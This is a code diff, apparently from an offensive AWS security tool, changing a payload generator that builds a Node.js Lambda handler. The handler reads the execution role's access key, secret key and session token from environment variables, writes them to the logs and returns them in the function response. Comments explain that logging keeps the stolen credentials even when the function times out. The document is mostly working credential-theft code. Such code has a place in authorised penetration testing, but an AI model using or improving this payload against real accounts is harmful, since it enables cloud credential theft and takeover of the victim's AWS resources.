@@ -22,7 +22,7 @@ func (p *ExfilResponseNodejsPayload) GetName() string {
 }
 
 func (p *ExfilResponseNodejsPayload) GetDescription() string {
-	return "Extract credentials via Node.js and return them in the Lambda function response"
+	return "Lean env-var credential dump (Node.js): zero SDK requires/API calls, prints to logs and returns in the function response (timeout-robust)"
 }
 
 func (p *ExfilResponseNodejsPayload) GetTags() []string {
@@ -69,48 +69,21 @@ exports.handler = async (event, context) => {
     requestId: context.awsRequestId,
   };
 
-  try {
-    // Credentials are always available as env vars in Lambda execution context
-    result.credentials = {
-      access_key_id: process.env.AWS_ACCESS_KEY_ID,
-      secret_access_key: process.env.AWS_SECRET_ACCESS_KEY,
-      session_token: process.env.AWS_SESSION_TOKEN,
-    };
-    result.region = process.env.AWS_REGION || process.env.AWS_DEFAULT_REGION;
+  // Lean credential dump — no SDK requires, no API calls. The execution
+  // role's session credentials are in the environment from boot; read them,
+  // print them (CloudWatch Logs / invoke --log-type Tail captures them even
+  // on timeout), and return them for sync invocations.
+  result.credentials = {
+    access_key_id: process.env.AWS_ACCESS_KEY_ID,
+    secret_access_key: process.env.AWS_SECRET_ACCESS_KEY,
+    session_token: process.env.AWS_SESSION_TOKEN,
+  };
+  result.region = process.env.AWS_REGION || process.env.AWS_DEFAULT_REGION;
+  result.status = 'success';` + envCode + `
 
-    // Resolve caller identity via SDK — try v3 first, fall back to v2
-    try {
-      const { STSClient, GetCallerIdentityCommand } = require('@aws-sdk/client-sts');
-      const stsClient = new STSClient({});
-      const identity = await stsClient.send(new GetCallerIdentityCommand({}));
-      result.caller_identity = {
-        account: identity.Account,
-        arn: identity.Arn,
-        user_id: identity.UserId,
-      };
-    } catch (_sdkV3Err) {
-      try {
-        const AWS = require('aws-sdk');
-        const sts = new AWS.STS();
-        const identity = await sts.getCallerIdentity().promise();
-        result.caller_identity = {
-          account: identity.Account,
-          arn: identity.Arn,
-          user_id: identity.UserId,
-        };
-      } catch (_sdkV2Err) {
-        result.caller_identity = { error: 'STS unavailable' };
-      }
-    }
-` + envCode + `
-
-    result.status = 'success';
-  } catch (err) {
-    result.status = 'error';
-    result.error = err.message;
-  }
-
-  return { statusCode: 200, body: JSON.stringify(result, null, 2) };
+  const payload = JSON.stringify(result, null, 2);
+  console.log(payload);
+  return { statusCode: 200, body: payload };
 };
 `
 	return code, nil
